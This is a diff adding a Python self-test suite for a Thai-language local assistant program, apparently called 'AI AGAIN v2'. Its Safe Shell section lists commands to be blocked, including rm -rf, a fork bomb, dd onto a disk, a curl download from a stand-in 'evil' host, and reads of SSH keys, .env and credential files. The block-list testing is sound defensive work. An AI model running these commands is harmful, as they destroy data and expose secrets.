@@ -1,0 +1,328 @@
+# -*- coding: utf-8 -*-
+"""
+selftest.py — ทดสอบตัวเองทั้งระบบ (Self-test)
+==============================================
+รันด้วย:  python main.py --selftest
+
+ทดสอบจริงทุกเส้นทางหลัก โดยใช้โฟลเดอร์ข้อมูลชั่วคราว (ไม่แตะข้อมูลจริงของพี่บอย):
+  1. ระบบไฟล์: สร้าง/อ่าน/บันทึก/กู้ไฟล์เสีย
+  2. การสอนความรู้ + สอนซ้ำ (ต้องอัปเดต ไม่ซ้ำ)
+  3. สอนสกิลหลายรูปแบบ (1. 2. 3. / บรรทัดใหม่ / ขีด)
+  4. Ask-when-unknown: ถามเรื่องที่ไม่มี → ต้องไม่เดา + จดคำถาม
+  5. ค้นหาความรู้ + คำพ้อง + พิมพ์ผิดเล็กน้อย
+  6. แก้ไข (ต้องยืนยันก่อนทับ) / ลบ
+  7. เรียนรู้จากไฟล์ (markdown, Q&A, =, ย่อหน้า)
+  8. Safe Shell: คำสั่งปลอดภัยผ่าน / คำสั่งอันตรายถูกบล็อก
+  9. ความจำแชทตัดที่ 20 ข้อความ
+ 10. export ข้อความสำรอง + forgot ไม่ลบของอื่น
+"""
+
+from __future__ import annotations
+
+import os
+import shutil
+import tempfile
+import traceback
+
+import commands
+import config as C
+import ingester
+import learner
+import storage
+
+
+class Report:
+    def __init__(self):
+        self.passed = 0
+        self.failed: list[str] = []
+
+    def check(self, name: str, condition: bool, detail: str = "") -> None:
+        if condition:
+            self.passed += 1
+            print(f"  ✅ {name}")
+        else:
+            self.failed.append(name)
+            print(f"  ❌ {name}" + (f" — {detail}" if detail else ""))
+
+
+def _fresh_db(memory_dir: str) -> dict:
+    """สร้าง db ใหม่ในโฟลเดอร์ชั่วคราว"""
+    C.MEMORY_DIR = memory_dir
+    C.MEMORY_PATH = os.path.join(memory_dir, "memory.json")
+    C.KNOWLEDGE_PATH = os.path.join(memory_dir, "knowledge.json")
+    C.SKILLS_PATH = os.path.join(memory_dir, "skills.json")
+    C.USER_PATH = os.path.join(memory_dir, "user.json")
+    C.BACKUP_PATH = os.path.join(memory_dir, "knowledge_backup.txt")
+    C.ensure_memory_dir()
+    return storage.load_all()
+
+
+def _run_suites(db: dict, report: Report, temp_dir: str) -> None:
+    import brain as brain_mod
+
+    # ---------------- 1) ระบบไฟล์ ----------------
+    print("\n[1] ระบบไฟล์ JSON")
+    report.check("โหลด db ได้ครบ 4 ชั้น",
+                 all(k in db for k in ("memory", "knowledge", "skills", "user")))
+    report.check("สร้างไฟล์ knowledge.json แล้ว", os.path.exists(C.KNOWLEDGE_PATH))
+
+    # หมายเหตุ: การกู้ไฟล์เสียและ lock ทดสอบแยกในข้อ [12] เพื่อไม่รบกวนข้อมูลชุดนี้
+
+    # ---------------- 2) การสอน ----------------
+    print("\n[2] การสอนความรู้ (Teach)")
+    result = learner.teach(
+        db, "วิธีเปลี่ยนน้ำมันเครื่อง",
+        "1. ถ่ายน้ำมันเก่า 2. เปลี่ยนกรอง 3. เติมใหม่ 1 ลิตร",
+    )
+    report.check("สอนความรู้ใหม่สำเร็จ", result["ok"] and result["status"] == "created")
+    report.check("ได้ id รูปแบบ K-0001", result["item"]["id"] == "K-0001", result["item"]["id"])
+    report.check("confidence = 100 (สอนเอง)", result["item"]["confidence"] == 100)
+
+    again = learner.teach(db, "วิธีเปลี่ยนน้ำมันเครื่อง", "ถ่ายเก่า ใส่ใหม่ 800 ซีซี")
+    report.check("สอนหัวข้อซ้ำ → อัปเดต ไม่สร้างใหม่",
+                 again["status"] == "updated" and len(db["knowledge"]["items"]) == 1)
+
+    # ---------------- 3) สกิล ----------------
+    print("\n[3] สกิล (Skills)")
+    skill = learner.teach_skill(db, "ตั้งศูนย์ล้อ", "1.ยกขาตั้ง 2.วัดแนวล้อ 3.ปรับสกรู")
+    report.check("สอนสกิลสำเร็จ + แยก 3 ขั้นตอน",
+                 skill["ok"] and len(skill["item"]["steps"]) == 3, str(skill["item"]["steps"]))
+    skill2 = learner.teach_skill(db, "เปลี่ยนยาง", "ถอดล้อ\nใส่ยางใหม่\nเติมลม")
+    report.check("สอนสกิลแบบขึ้นบรรทัดใหม่ได้", len(skill2["item"]["steps"]) == 3)
+    parsed = learner.split_steps("- ถอดฝา - เปิดวาล์ว - เติมน้ำ")
+    report.check("แยกขั้นตอนด้วยขีด (-) ได้", len(parsed) == 3, str(parsed))
+
+    # ---------------- 4) Ask when unknown ----------------
+    print("\n[4] ตอบไม่ได้ → ถามให้สอน (ไม่เดา)")
+    b = brain_mod.Brain(db)
+    unknown = b.think("วิธีตั้งไฟหน้าสปอร์ต台湾")
+    report.check("ไม่รู้ → needs_teaching = True", unknown["needs_teaching"] is True)
+    report.check("ข้อความขอให้สอนมีคำว่า /สอน", "/สอน" in unknown["reply"])
+    report.check("จดคำถามไว้ใน unknown_log", len(db["memory"]["unknown_log"]) == 1)
+
+    same = b.think("วิธีตั้งไฟหน้าสปอร์ต台湾")
+    report.check("ถามซ้ำ → นับครั้งที่ถามเพิ่ม",
+                 db["memory"]["unknown_log"][0]["count"] == 2)
+
+    # ---------------- 5) ค้นหา + คำพ้อง ----------------
+    print("\n[5] ค้นความจำ")
+    hits = learner.search_knowledge(db, "เปลี่ยนน้ำมันเครื่อง")
+    report.check("ค้นด้วยหัวข้อตรง ๆ เจอ", len(hits) >= 1 and hits[0]["topic"] == "วิธีเปลี่ยนน้ำมันเครื่อง")
+    hits_syn = learner.search_knowledge(db, "motorcycle oil")
+    report.check("ค้นด้วยภาษาอังกฤษ (คำพ้อง) เจอ", len(hits_syn) >= 1)
+    hits_typo = learner.search_knowledge(db, "วิธีเปลี่ยนนำ้มันเครือง")  # พิมพ์ผิด
+    report.check("พิมพ์ผิดเล็กน้อยยังเจอ", len(hits_typo) >= 1)
+    report.check("ค้นเรื่องที่ไม่มี → ไม่เจอ", learner.search_knowledge(db, "ไดนาโมเครื่องบิน") == [])
+
+    answered = b.think("เปลี่ยนน้ำมันเครื่องยังไง")
+    report.check("ถามแล้วตอบได้ + อ้างอิงเวลา",
+                 "/สอน" not in answered["reply"] and "จากที่พี่สอนผมเมื่อ" in answered["reply"])
+
+    # ---------------- 6) แก้ไข / ลบ ----------------
+    print("\n[6] แก้ไข/ลบความรู้")
+    fixed = learner.propose_update(db, "วิธีเปลี่ยนน้ำมันเครื่อง", "ถ่าย 800 ซีซี ใส่ 900 ซีซี")
+    report.check("เสนอแก้ → เก็บเป็น pending (ยังไม่ทับ)",
+                 fixed["ok"] and db["knowledge"]["items"][0]["answer"].startswith("ถ่ายเก่า"))
+    confirmed = learner.confirm_pending(db)
+    report.check("ยืนยัน → เขียนทับจริง",
+                 confirmed["ok"] and "900 ซีซี" in db["knowledge"]["items"][0]["answer"])
+
+    learner.teach(db, "ราคาเปลี่ยนน้ำมัน", "150 บาท")
+    forgot = learner.forget(db, "ราคาเปลี่ยนน้ำมัน")
+    report.check("ลบความรู้ได้", forgot["ok"] and len(forgot["removed"]) == 1)
+    report.check("ลบแล้วเรื่องอื่นยังอยู่",
+                 any(i["topic"] == "วิธีเปลี่ยนน้ำมันเครื่อง" for i in db["knowledge"]["items"]))
+    report.check("ลบเรื่องที่ไม่มี → ok=False", learner.forget(db, "เรื่องที่ไม่มีจริง")["ok"] is False)
+
+    # ---------------- 7) เรียนรู้จากไฟล์ ----------------
+    print("\n[7] เรียนรู้จากไฟล์ (Ingest)")
+    md_path = os.path.join(temp_dir, "notes.md")
+    with open(md_path, "w", encoding="utf-8") as fh:
+        fh.write("# เปลี่ยนโซ่\nต้องตั้งความตึงประมาณ 2 ซม.\n\n# ตั้งไฟหน้า\nปรับสกรูใต้ไฟหน้า 2 รอบ\n")
+    before = len(db["knowledge"]["items"])
+    md_result = ingester.learn_from_file(db, md_path)
+    report.check("อ่านไฟล์ .md ได้ 2 หัวข้อ", md_result["ok"] and len(md_result["saved"]) == 2,
+                 str([s["topic"] for s in md_result["saved"]]))
+
+    qa_path = os.path.join(temp_dir, "faq.txt")
+    with open(qa_path, "w", encoding="utf-8") as fh:
+        fh.write("ถาม: อ่านยางยังไง\nตอบ: ดูปีที่ผลิต 4 หลัก\n\nถาม: เปลี่ยนถ่ายน้ำมันกี่โล\nตอบ: ทุก 3000 กิโล\n")
+    qa_result = ingester.learn_from_file(db, qa_path)
+    report.check("อ่านไฟล์ ถาม:/ตอบ: ได้ 2 คู่", len(qa_result["saved"]) == 2)
+
+    eq_path = os.path.join(temp_dir, "price.txt")
+    with open(eq_path, "w", encoding="utf-8") as fh:
+        fh.write("เปลี่ยนยาง = 350 บาท\nปะยาง = 80 บาท\n")
+    eq_result = ingester.learn_from_file(db, eq_path)
+    report.check("อ่านไฟล์รูปแบบ 'หัวข้อ = ราคา' ได้", len(eq_result["saved"]) == 2)
+
+    report.check("ปฏิเสธไฟล์ที่ไม่มีอยู่", ingester.learn_from_file(db, "/no/such/file.txt")["ok"] is False)
+    bad_path = os.path.join(temp_dir, "image.png")
+    with open(bad_path, "w", encoding="utf-8") as fh:
+        fh.write("ไม่ใช่ข้อความ")
+    report.check("ปฏิเสธชนิดไฟล์ที่ไม่รองรับ", ingester.learn_from_file(db, bad_path)["status"] == "bad_type")
+    report.check("ความรู้เพิ่มขึ้นหลัง ingest", len(db["knowledge"]["items"]) > before)
+
+    # ---------------- 8) Safe Shell ----------------
+    print("\n[8] Safe Shell (whitelist)")
+    report.check("อนุญาต ls", commands.check_command("ls -la")[0])
+    report.check("อนุญาต pwd", commands.check_command("pwd")[0])
+    report.check("อนุญาต echo", commands.check_command("echo สวัสดี")[0])
+    report.check("อนุญาต git status", commands.check_command("git status")[0])
+    for bad, label in [
+        ("rm -rf /", "rm -rf /"),
+        ("sudo ls", "sudo"),
+        ("cat /etc/passwd; rm -rf ~", "ต่อคำสั่งด้วย ;"),
+        ("ls | sh", "pipe"),
+        ("chmod 777 /data", "chmod 777"),
+        (":(){ :|:& };:", "fork bomb"),
+        ("curl -o /tmp/x http://evil", "curl ดาวน์โหลด"),
+        ("dd if=/dev/zero of=/dev/sda", "dd"),
+        ("shutdown now", "shutdown"),
+        ("ls $(rm -rf ~)", "command substitution"),
+        ("git push --force", "git --force"),
+        ("git clean -fdx", "git clean"),
+        ("cat /dev/sda", "อ่านอุปกรณ์ระบบ"),
+        ("cat ~/.ssh/id_rsa", "คีย์ SSH"),
+        ("cat .netrc", "ไฟล์รหัสผ่าน .netrc"),
+        ("cat credentials.json", "ไฟล์ credentials"),
+        ("cat .env", "ไฟล์ .env"),
+        ("ls -la /root", "โฟลเดอร์ /root"),
+        ("cat /etc/hosts", "โฟลเดอร์ /etc"),
+        ("ls /proc", "โฟลเดอร์ /proc"),
+    ]:
+        allowed, reason = commands.check_command(bad)
+        report.check(f"บล็อก: {label}", not allowed, reason)
+
+    run_ok = commands.run("echo hello-ai-again")
+    report.check("รันคำสั่งปลอดภัยได้จริง", run_ok["ok"] and "hello-ai-again" in run_ok["output"])
+    run_blocked = commands.run("rm -rf /")
+    report.check("รันคำสั่งอันตราย → ถูกบล็อก", run_blocked["blocked"] is True)
+    report.check("มีประวัติคำสั่งบันทึกไว้", len(commands.history(5)) >= 1)
+
+    # ---------------- 9) ความจำแชท ----------------
+    print("\n[9] ความจำแชท (ชั้นที่ 1)")
+    for index in range(30):
+        learner.save_message(db, "owner", f"ข้อความทดสอบ {index}")
+    report.check("เก็บแชทไม่เกิน 20 ข้อความ", len(db["memory"]["messages"]) == 20)
+    report.check("เก็บข้อความล่าสุดไว้ (ไม่ใช่ของเก่า)",
+                 db["memory"]["messages"][-1]["text"] == "ข้อความทดสอบ 29")
+
+    # ---------------- 10) Export ----------------
+    print("\n[10] Export / โปรไฟล์ / สรุป")
+    path = storage.write_export(db)
+    with open(path, "r", encoding="utf-8") as fh:
+        exported = fh.read()
+    report.check("ไฟล์สำรองถูกสร้าง", os.path.exists(path))
+    report.check("ไฟล์สำรองมีหัวข้อความรู้",
+                 "วิธีเปลี่ยนน้ำมันเครื่อง" in exported)
+    report.check("ไฟล์สำรองมีสกิล", "ตั้งศูนย์ล้อ" in exported)
+
+    summary = learner.summary_today(db)
+    report.check("สรุปวันนี้เห็นการเรียนรู้ใหม่", summary["total"] > 0)
+
+    pref = learner.remember_preference(db, "พี่บอยชอบเพลงลูกทุ่งอีสาน")
+    report.check("จำรสนิยมลง user.json", pref["ok"] and any("ลูกทุ่ง" in p for p in db["user"]["preferences"]))
+    dup = learner.remember_preference(db, "พี่บอยชอบเพลงลูกทุ่งอีสาน")
+    report.check("จำซ้ำไม่เพิ่มข้อมูลซ้ำ", dup["status"] == "duplicate")
+
+    stats = learner.stats(db)
+    report.check("สถิตินับความรู้ถูก", stats["knowledge"] == len(db["knowledge"]["items"]))
+
+    # ---------------- 11) การแสดงผล + ช่องทางอนาคต ----------------
+    print("\n[11] การแสดงผล และช่องทางอนาคต")
+    pretty = C.prettify_answer("1.ถ่ายน้ำมันเก่า 2.เปลี่ยนกรอง 3.เติมใหม่")
+    report.check("แยกขั้นตอนแบบ 1. 2. 3. ให้อ่านง่าย", pretty.count("\n") == 2, repr(pretty))
+    report.check("ข้อความธรรมดาไม่ถูกจัดใหม่",
+                 C.prettify_answer("ราคา 150 บาท") == "ราคา 150 บาท")
+
+    import future
+
+    draw = future.draw_image("มอเตอร์ไซค์คลาสสิก")
+    report.check("draw_image คืนสถานะพร้อมต่อ API",
+                 draw["ok"] and draw["status"] == "not_configured")
+    music = future.make_music("รักที่ร้านซ่อม")
+    report.check("make_music คืนโครงเพลง", music["ok"] and len(music["structure"]) >= 5)
+    report.check("channel_status ทำงาน", len(future.channel_status()) >= 4)
+
+    # ---------------- 12) บันทึก/โหลดซ้ำ + ความทนทานของไฟล์ ----------------
+    print("\n[12] บันทึกแล้วโหลดใหม่ + ความทนทานของไฟล์")
+    storage.save_all(db)
+    reloaded = storage.load_all()
+    report.check("โหลดกลับมาได้ความรู้เท่าเดิม",
+                 len(reloaded["knowledge"]["items"]) == len(db["knowledge"]["items"]))
+    report.check("โหลดกลับมาได้สกิลเท่าเดิม",
+                 len(reloaded["skills"]["items"]) == len(db["skills"]["items"]))
+    report.check("มีไฟล์สำรอง .bak", os.path.exists(C.KNOWLEDGE_PATH + ".bak"))
+    report.check("ไม่มีไฟล์ชั่วคราวค้าง", not os.path.exists(C.KNOWLEDGE_PATH + ".tmp"))
+
+    # lock กันเขียนชนกัน
+    report.check("จอง lock ได้", storage.acquire_lock() is True)
+    report.check("จอง lock ซ้ำไม่ได้", storage.acquire_lock() is False)
+    storage.release_lock()
+    report.check("ปลด lock แล้วจองใหม่ได้", storage.acquire_lock() is True)
+    storage.release_lock()
+
+    # กู้ไฟล์เสีย — ทำในโฟลเดอร์แยก เพื่อไม่รบกวนข้อมูลชุดหลัก
+    print("\n[12ข] กู้ไฟล์เสีย (ใช้โฟลเดอร์แยก)")
+    recovery_dir = os.path.join(temp_dir, "recovery")
+    saved_paths = (C.MEMORY_DIR, C.MEMORY_PATH, C.KNOWLEDGE_PATH, C.SKILLS_PATH,
+                   C.USER_PATH, C.BACKUP_PATH)
+    try:
+        rdb = _fresh_db(recovery_dir)
+        learner.teach(rdb, "ความรู้กันหาย", "ข้อมูลสำคัญมาก")
+        learner.teach(rdb, "ความรู้ที่สอง", "ข้อมูลอีกอัน")
+        with open(C.KNOWLEDGE_PATH, "w", encoding="utf-8") as fh:
+            fh.write('{"items": [')  # JSON พัง
+        recovered = storage.load_all()
+        report.check("ไฟล์เสีย → กู้คืนได้", isinstance(recovered["knowledge"], dict))
+        report.check("ไฟล์เสียถูกเก็บไว้เป็นหลักฐาน (ไม่ลบเงียบ)",
+                     any(".broken-" in name for name in os.listdir(recovery_dir)))
+        report.check("กู้ข้อมูลรอบก่อนหน้าจาก .bak ได้",
+                     any(i["topic"] == "ความรู้กันหาย" for i in recovered["knowledge"]["items"]))
+    finally:
+        (C.MEMORY_DIR, C.MEMORY_PATH, C.KNOWLEDGE_PATH, C.SKILLS_PATH,
+         C.USER_PATH, C.BACKUP_PATH) = saved_paths
+
+
+def run() -> int:
+    """รันชุดทดสอบทั้งหมดในโฟลเดอร์ชั่วคราว คืน exit code"""
+    original_dir = C.MEMORY_DIR
+    temp_dir = tempfile.mkdtemp(prefix="ai_again_selftest_")
+    print("=" * 58)
+    print("  AI AGAIN v2 — SELF TEST")
+    print("=" * 58)
+    print(f"  โฟลเดอร์ทดสอบ: {temp_dir}")
+
+    report = Report()
+    try:
+        db = _fresh_db(temp_dir)
+        _run_suites(db, report, temp_dir)
+    except Exception:  # noqa: BLE001 — โชว์ stack trace ให้เห็นจุดพัง
+        traceback.print_exc()
+        report.failed.append("เกิด exception ระหว่างทดสอบ")
+    finally:
+        shutil.rmtree(temp_dir, ignore_errors=True)
+        # คืนค่าโฟลเดอร์เดิม
+        C.MEMORY_DIR = original_dir
+        C.MEMORY_PATH = os.path.join(original_dir, "memory.json")
+        C.KNOWLEDGE_PATH = os.path.join(original_dir, "knowledge.json")
+        C.SKILLS_PATH = os.path.join(original_dir, "skills.json")
+        C.USER_PATH = os.path.join(original_dir, "user.json")
+        C.BACKUP_PATH = os.path.join(original_dir, "knowledge_backup.txt")
+
+    print("\n" + "=" * 58)
+    total = report.passed + len(report.failed)
+    if report.failed:
+        print(f"  ผลลัพธ์: ผ่าน {report.passed}/{total} — ล้มเหลว {len(report.failed)}")
+        for name in report.failed:
+            print(f"    ❌ {name}")
+        print("=" * 58)
+        return 1
+    print(f"  ผลลัพธ์: ผ่านทั้งหมด {report.passed}/{total} ✅")
+    print("=" * 58)
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(run())
